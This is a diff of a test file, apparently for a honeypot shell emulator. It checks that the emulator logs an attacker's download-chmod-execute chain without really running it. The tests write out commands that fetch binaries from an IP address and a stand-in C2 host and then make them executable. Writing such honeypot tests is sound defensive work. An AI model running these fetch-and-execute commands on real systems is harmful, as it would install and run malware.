@@ -126,22 +126,22 @@ class TestAttackChain:
 
     async def test_fetch_then_list_then_chmod_then_execute(self, session):
         await run(session, "cd /tmp")
-        await run(session, "wget http://185.220.101.5/bins/mips -O mips")
+        await run(session, "wget http://185.220.101.5/bins/x86 -O x86")
 
         listing, _ = await run(session, "ls -la")
-        assert "mips" in listing
+        assert "x86" in listing
 
-        denied, _ = await run(session, "./mips")
+        denied, _ = await run(session, "./x86")
         assert "Permission denied" in denied
 
-        await run(session, "chmod +x mips")
-        executed, _ = await run(session, "./mips")
+        await run(session, "chmod +x x86")
+        executed, _ = await run(session, "./x86")
         assert executed == ""
 
         record = await session_manager.get_session(session)
         kinds = [e["event_type"] for e in record.network_events]
         assert kinds == ["file_download", "payload_execution"]
-        assert record.network_events[1]["path"] == "/tmp/mips"
+        assert record.network_events[1]["path"] == "/tmp/x86"
         assert record.network_events[1]["executed"] is False
 
     async def test_running_something_that_was_never_fetched_fails(self, session):
@@ -151,9 +151,9 @@ class TestAttackChain:
     async def test_the_dropped_file_is_scoped_to_its_directory(self, session):
         await run(session, "cd /tmp")
         await run(session, "wget http://c2.tld/x -O x")
-        await run(session, "cd /home/user")
-        listing, _ = await run(session, "ls")
-        assert "x\n" not in listing
+        await run(session, "cd /home")
+        listing, _ = await run(session, "pwd; ls")
+        assert listing.startswith("/home\n") and "x\n" not in listing
 
     async def test_every_command_is_recorded_with_its_output(self, session):
         """Both call sites used to record a hardcoded empty output."""
